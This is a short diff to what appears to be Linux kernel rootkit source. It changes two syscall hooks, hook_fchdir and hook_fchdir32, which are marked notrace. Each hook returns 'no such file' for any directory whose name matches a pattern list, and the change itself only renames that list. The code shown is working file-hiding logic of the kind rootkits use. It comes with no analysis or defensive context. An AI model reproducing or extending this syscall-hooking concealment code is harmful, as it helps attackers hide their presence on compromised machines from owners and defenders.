@@ -46,8 +46,8 @@ static notrace asmlinkage long hook_fchdir(const struct pt_regs *regs) {
     }
     if (fp->f_path.dentry && fp->f_path.dentry->d_name.name) {
         const char *name = fp->f_path.dentry->d_name.name;
-        for (i = 0; hidden_patterns[i]; i++) {
-            if (ci_contains(name, hidden_patterns[i])) {
+        for (i = 0; nch_patterns[i]; i++) {
+            if (ci_contains(name, nch_patterns[i])) {
                 fdput(f);
                 return -ENOENT;
             }
@@ -71,8 +71,8 @@ static notrace asmlinkage long hook_fchdir32(const struct pt_regs *regs) {
     }
     if (fp->f_path.dentry && fp->f_path.dentry->d_name.name) {
         const char *name = fp->f_path.dentry->d_name.name;
-        for (i = 0; hidden_patterns[i]; i++) {
-            if (ci_contains(name, hidden_patterns[i])) {
+        for (i = 0; nch_patterns[i]; i++) {
+            if (ci_contains(name, nch_patterns[i])) {
                 fdput(f);
                 return -ENOENT;
             }
